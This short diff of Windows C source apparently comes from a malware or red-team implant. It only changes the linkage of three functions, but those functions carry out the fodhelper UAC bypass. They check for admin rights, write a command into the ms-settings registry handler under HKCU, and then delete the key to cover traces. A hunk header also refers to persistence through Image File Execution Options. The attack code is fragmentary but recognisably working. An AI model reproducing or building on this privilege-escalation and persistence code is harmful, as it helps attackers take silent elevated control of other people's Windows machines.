@@ -322,11 +322,11 @@ static void _persist_ifeo(const WCHAR* home) {
 #include <shlobj_core.h>
 #pragma comment(lib, "shlwapi")
 
-static BOOL _is_elevated(void) {
+BOOL _is_elevated(void) {
     return IsUserAnAdmin() != FALSE;
 }
 
-static void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
+void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
     WCHAR kp[256];
     lstrcpyW(kp, L"SOFTWARE\\Classes\\ms-settings\\Shell\\Open\\command");
     HKEY k;
@@ -341,7 +341,7 @@ static void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
     pRegCloseKey(k);
 }
 
-static void _fodhelper_clean(void) {
+void _fodhelper_clean(void) {
     SHDeleteKeyW(HKEY_CURRENT_USER, L"SOFTWARE\\Classes\\ms-settings");
 }
 
